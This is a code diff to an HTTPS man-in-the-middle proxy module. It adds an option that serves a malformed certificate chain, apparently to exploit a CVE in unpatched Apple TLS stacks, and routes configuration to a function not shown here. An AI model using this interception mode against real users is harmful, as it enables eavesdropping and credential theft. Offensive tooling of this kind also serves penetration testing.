@@ -60,6 +60,10 @@ func NewHttpsProxy(s *session.Session) *HttpsProxy {
 		"2048",
 		"Number of bits of the RSA private key of the spoofed per-host certificates. Values below 2048 are rejected by clients enforcing OpenSSL security level >= 2."))
 
+	mod.AddParam(session.NewBoolParameter("https.proxy.cve_2026_114015",
+		"false",
+		"Serve a CVE-2026-114015 malformed leaf certificate chain followed by the real origin chain during MITM. Works only against unpatched Apple TLS stacks; patched Apple and strict clients reject it. Ignores https.proxy.ca.* settings."))
+
 	tls.CertConfigToModule("https.proxy", &mod.SessionModule, tls.DefaultSpoofConfig)
 	tls.CAConfigToModule("https.proxy", &mod.SessionModule)
 
@@ -127,6 +131,7 @@ func (mod *HttpsProxy) Configure() error {
 	var whitelist string
 	var blacklist string
 	var leafBits int
+	var cve2026114015 bool
 
 	if mod.Running() {
 		return session.ErrAlreadyStarted(mod.Name())
@@ -150,10 +155,19 @@ func (mod *HttpsProxy) Configure() error {
 		return err
 	} else if err, leafBits = mod.IntParam("https.proxy.leaf.bits"); err != nil {
 		return err
+	} else if err, cve2026114015 = mod.BoolParam("https.proxy.cve_2026_114015"); err != nil {
+		return err
 	}
 
 	mod.proxy.Blacklist = str.Comma(blacklist)
 	mod.proxy.Whitelist = str.Comma(whitelist)
+
+	if cve2026114015 {
+		mod.Warning("CVE-2026-114015 malformed leaf mode enabled: only unpatched Apple TLS stacks will accept the forged chain")
+		err := mod.proxy.ConfigureTLSMalformedLeaf(address, proxyPort, httpPort, doRedirect, scriptPath, jsToInject, stripSSL)
+		mod.State.Store("stripper", mod.proxy.Stripper)
+		return err
+	}
 
 	caCfg, err := tls.CAConfigFromModule("https.proxy", mod.SessionModule)
 	if err != nil {
